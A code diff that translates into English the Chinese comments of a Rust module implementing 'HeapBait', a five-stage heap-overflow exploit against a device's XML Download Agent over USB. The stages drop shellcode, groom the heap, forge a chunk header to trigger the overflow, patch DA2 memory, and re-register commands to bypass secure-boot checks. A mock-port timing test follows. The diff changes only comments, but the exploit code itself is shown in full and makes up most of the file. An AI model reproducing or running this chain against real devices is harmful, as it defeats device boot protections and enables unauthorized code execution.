@@ -1,24 +1,24 @@
-//! HeapBait 五阶段设备侧执行链（Phase C 接线）。
+//! HeapBait five-stage device-side execution chain (wired in Phase C).
 //!
-//! 依托 [`XmlProtocol`] 现有原语（send_cmd / download_data / ack / read_data /
-//! lifetime_ack）复刻上游 penumbra `HeapBait::run` 的 USB 时序：
+//! Built on existing [`XmlProtocol`] primitives (send_cmd / download_data / ack / read_data /
+//! lifetime_ack), reproducing upstream penumbra `HeapBait::run` USB timing:
 //!
-//! 1. 投放 shellcode：AIO1 命令 + `download_data(shellcode)`；
-//! 2. 堆整形：AIO2 超长文件名命令；
-//! 3. 触发溢出：`read_data` / `ack` 交互 + 伪造堆块头 + 哨兵；
-//! 4. 写回 DA2 补丁：逐块 `EXP-PATCH-MEM` + `download_data`；
-//! 5. 重注册命令：`EXP-CALL-FUNC` 触发。
+//! 1. drop shellcode: AIO1 command + `download_data(shellcode)`;
+//! 2. heap grooming: AIO2 oversized-filename command;
+//! 3. trigger overflow: `read_data` / `ack` exchange + forged chunk header + sentinel;
+//! 4. write back DA2 patches: per-chunk `EXP-PATCH-MEM` + `download_data`;
+//! 5. re-register commands: `EXP-CALL-FUNC` trigger.
 //!
-//! # 绝对防御与仿真边界（诚实标注）
+//! # Absolute defense and simulation boundary (honest annotation)
 //!
-//! - 所有下载字节数来自 [`HeapBaitPlan`]，逐块校验后发送；任何长度/边界异常
-//!   立即中止，不猜、不静默截断。
-//! - 单元测试用脚本化 MockPort 验证**命令/数据流时序不死锁、字节数一致**；
-//!   这**不是**"堆溢出在真实设备上成功"的证明。堆整形与越界写是设备侧行为，
-//!   只能由用户在真机上验证。本层绝不伪造 POC 成功结果。
+//! - All download byte counts come from [`HeapBaitPlan`], validated per chunk before sending; any length/boundary anomaly
+//!   aborts immediately - no guesses, no silent truncation.
+//! - Unit tests use a scripted MockPort to verify **command/data-flow timing does not deadlock and byte counts match**;
+//!   this is **not** proof of "heap overflow succeeding on real hardware". Grooming and OOB writes are device-side,
+//!   verifiable only by the user on hardware. This layer never fabricates POC success.
 //!
-//! `run_heapbait` 为公共入口、已由本模块仿真测试验证时序；端到端主命令链接线
-//! （DA 加载 → plan → run）仍需真机数据，接入前对 dead_code 显式放行（诚实标注）。
+//! `run_heapbait` is the public entry, its timing verified by this module's simulated tests; end-to-end main-command wiring
+//! (DA load -> plan -> run) still needs hardware data; dead_code explicitly allowed until then (honest annotation).
 #![allow(dead_code)]
 
 use log::info;
@@ -29,17 +29,17 @@ use crate::exploit::heapbait::{
     AIO1_NAME, AIO2_NAME_LEN, BAITED_SENTINEL, HeapBaitPlan, OVERFLOW_ADVERTISE, USB_DATA_SIZE,
 };
 
-/// 通过 XML DA 协议触发 HeapBait。
+/// Trigger HeapBait through the XML DA protocol.
 ///
-/// 前提：设备已运行 V6/XML DA1，且 `XmlSession::initialize` 已完成。成功返回后
-/// DA2 内存被就地打补丁、命令重注册。
+/// Prerequisite: device is running V6/XML DA1 and `XmlSession::initialize` is done. On success,
+/// DA2 memory is patched in place and commands are re-registered.
 pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<(), XmlProtoError> {
-    // ---- Stage 1：投放 shellcode（NOP 雪橇 + hakujoudai）----
+    // ---- Stage 1: drop shellcode (NOP sled + hakujoudai) ----
     info!("[HeapBait] 投放 shellcode ({} 字节)", plan.shellcode.len());
     xml.send_cmd(&cmd::security_set_allinone_signature(AIO1_NAME))?;
     let mut reader = plan.shellcode.as_slice();
     let sent = xml.download_data(plan.shellcode.len(), &mut reader, &mut |_, _| {})?;
-    // 绝对防御：实际发送字节必须与声明长度一致
+    // Absolute defense: bytes actually sent must match the declared length
     if sent != plan.shellcode.len() {
         return Err(XmlProtoError::Protocol(format!(
             "HeapBait shellcode 发送字节数不符: {} != {}",
@@ -49,14 +49,14 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
     }
     xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd)?;
 
-    // ---- Stage 2：堆整形（5000 字节超长文件名）----
+    // ---- Stage 2: heap grooming (5000-byte oversized filename) ----
     let aio2 = cmd::security_set_allinone_signature(&"A".repeat(AIO2_NAME_LEN));
     xml.send_cmd(&aio2)?;
     xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd)?;
 
-    // ---- Stage 3：触发溢出，覆写相邻堆块头 ----
+    // ---- Stage 3: trigger overflow, overwrite the adjacent chunk header ----
     let payload = plan.overflow_payload();
-    // 绝对防御：溢出负载必须恰为 USB_DATA_SIZE + 堆块头长度
+    // Absolute defense: overflow payload must be exactly USB_DATA_SIZE + chunk-header length
     if payload.len() < USB_DATA_SIZE {
         return Err(XmlProtoError::Protocol("HeapBait 溢出负载过短".into()));
     }
@@ -74,7 +74,7 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
 
     info!("[HeapBait] shellcode 落堆 @ 0x{:X}", plan.sled_addr);
 
-    // ---- Stage 4：写回 DA2 补丁（等长就地改写）----
+    // ---- Stage 4: write back DA2 patches (equal-length in-place rewrite) ----
     for chunk in &plan.da2_patches {
         let address = plan.da2_addr.wrapping_add(chunk.offset as u32);
         info!(
@@ -98,7 +98,7 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
         xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd)?;
     }
 
-    // ---- Stage 5：重注册全部命令，绕过部分 DA 版本 SBC 校验 ----
+    // ---- Stage 5: re-register all commands, bypassing SBC checks on some DA versions ----
     xml.send_cmd(&cmd::exp_call_func(plan.all_cmds))?;
     xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd)?;
 
@@ -117,13 +117,13 @@ mod tests {
     use crate::exploit::heapbait::{DiffChunk, HakujoudaiParams, SLED_OFF};
     use crate::preloader::transport::BromTransport;
 
-    /// 脚本化 MockPort：按 host 写入动态推进应答（比静态脚本健壮）。
+    /// Scripted MockPort: advance replies dynamically based on host writes (more robust than a static script).
     ///
-    /// 只模拟 XML 帧级 ACK 时序，不模拟真实堆溢出。
+    /// Simulates only XML frame-level ACK timing, not the real heap overflow.
     struct ScriptPort {
-        /// host → device 写入累计（供断言命令序列）
+        /// host -> device cumulative writes (for asserting the command sequence)
         written: Rc<RefCell<Vec<u8>>>,
-        /// device → host 待读字节队列
+        /// device -> host pending-read byte queue
         rx: std::collections::VecDeque<u8>,
         timeout: Duration,
     }
@@ -181,29 +181,29 @@ mod tests {
         }
     }
 
-    /// 为一个 `send_cmd(xml)` 预置应答：CMD:START 帧 + OK ACK。
+    /// Preset a reply for one `send_cmd(xml)`: CMD:START frame + OK ACK.
     fn script_send_cmd(port: &mut ScriptPort) {
         port.push_flow(b"<command>CMD:START</command>");
         port.push_ok();
     }
 
-    /// 为 `lifetime_ack(CmdEnd)` 预置应答：仅需 CMD:END 帧（ACK 是写出，不读）。
+    /// Preset a reply for `lifetime_ack(CmdEnd)`: only a CMD:END frame (ACK is written, not read).
     fn script_end(port: &mut ScriptPort) {
         port.push_flow(b"<command>CMD:END</command>");
     }
 
-    /// 为一个 `download_data(size)` 预置应答（size 小、单块）：
-    /// DOWNLOAD-FILE 帧(含 packet_length) + OK + OK@size + OK +
-    /// 每块: OK(ack0) + OK(read_ack) + OK(read_ack after data)
+    /// Preset a reply for one `download_data(size)` (small size, single chunk):
+    /// DOWNLOAD-FILE frame (with packet_length) + OK + OK@size + OK +
+    /// per chunk: OK(ack0) + OK(read_ack) + OK(read_ack after data)
     fn script_download(port: &mut ScriptPort, _size: usize, packet_len: usize) {
         let xml = format!(
             "<command>CMD:DOWNLOAD-FILE</command><arg><packet_length>0x{:X}</packet_length></arg>\0",
             packet_len
         );
         port.push_flow(xml.as_bytes());
-        // process_download_data：ack(None)[写] → ack(size)[写] → read_ack[读] →
-        // 循环 ack(0)[写] → read_ack[读] → send[写] → read_ack[读]
-        // 故设备侧需回 3 个 OK（单块场景）。
+        // process_download_data: ack(None)[write] -> ack(size)[write] -> read_ack[read] ->
+        // loop ack(0)[write] -> read_ack[read] -> send[write] -> read_ack[read]
+        // so the device side must reply with 3 OKs (single-chunk case).
         port.push_ok();
         port.push_ok();
         port.push_ok();
@@ -212,7 +212,7 @@ mod tests {
     fn small_plan() -> HeapBaitPlan {
         use crate::exploit::heapbait::build_overflow_header;
         HeapBaitPlan {
-            shellcode: vec![0x1F, 0x20, 0x03, 0xD5], // 1 条 ARM64 NOP
+            shellcode: vec![0x1F, 0x20, 0x03, 0xD5], // one ARM64 NOP
             da2_addr: 0x4000_0000,
             sled_addr: 0x4000_0000u32.wrapping_add(SLED_OFF),
             overflow_header: build_overflow_header(0x1234, 0x5678, true),
@@ -227,9 +227,9 @@ mod tests {
     #[test]
     fn run_heapbait_drives_full_sequence_without_deadlock() {
         use std::io::Cursor;
-        let _ = Cursor::<&[u8]>::new; // 保持导入稳定
-        // 本测试验证：完整五阶段在脚本化 ACK 下能跑通、字节数一致、无读越界。
-        // 注意：这是 XML 帧级时序仿真，不验证真实堆溢出效果。
+        let _ = Cursor::<&[u8]>::new; // keep the import stable
+        // This test verifies: all five stages run under scripted ACKs, byte counts match, no read overrun.
+        // Note: this is XML frame-level timing simulation, not verification of real heap-overflow effects.
         let written = Rc::new(RefCell::new(Vec::new()));
         let mut port = ScriptPort::new(Rc::clone(&written));
 
@@ -245,17 +245,17 @@ mod tests {
         script_send_cmd(&mut port);
         script_end(&mut port);
 
-        // Stage 3: read_data[读] + ack[写] + ack(advertise)[写] + read_ack[读]
-        //          + ack(0)[写] + read_ack[读] + send[写] + read_ack[读]
-        //          + send(sentinel)[写] + read_ack[读] + lifetime_ack[读END]
+        // Stage 3: read_data[read] + ack[write] + ack(advertise)[write] + read_ack[read]
+        // + ack(0)[write] + read_ack[read] + send[write] + read_ack[read]
+        // + send(sentinel)[write] + read_ack[read] + lifetime_ack[readEND]
         port.push_ok(); // read_data
         port.push_ok(); // read_ack #1
         port.push_ok(); // read_ack #2
         port.push_ok(); // read_ack #3
-        port.push_ok(); // read_ack #4 (after sentinel，错误被吞)
-        script_end(&mut port); // lifetime_ack CmdEnd（错误被吞）
+        port.push_ok(); // read_ack #4 (after sentinel, error swallowed)
+        script_end(&mut port); // lifetime_ack CmdEnd (error swallowed)
 
-        // Stage 4: 1 个补丁块: send_cmd + download + lifetime_ack
+        // Stage 4: 1 patch chunk: send_cmd + download + lifetime_ack
         script_send_cmd(&mut port);
         script_download(&mut port, plan.da2_patches[0].new.len(), packet_len);
         script_end(&mut port);
@@ -268,13 +268,13 @@ mod tests {
         let result = run_heapbait(&mut xml, &plan);
         assert!(result.is_ok(), "时序仿真失败: {:?}", result);
 
-        // 断言关键命令确实下发（obf! 运行时还原明文）
+        // assert key commands were actually sent (obf! restores plaintext at runtime)
         let write_guard = written.borrow();
         let writes = String::from_utf8_lossy(&write_guard);
         assert!(writes.contains("EXP-PATCH-MEM"), "未下发 EXP-PATCH-MEM");
         assert!(writes.contains("EXP-CALL-FUNC"), "未下发 EXP-CALL-FUNC");
         assert!(writes.contains("SECURITY-SET-ALLINONE-SIGNATURE"));
-        // shellcode 字节确实进入写流
+        // shellcode bytes actually entered the write stream
         for b in &plan.shellcode {
             assert!(written.borrow().contains(b));
         }
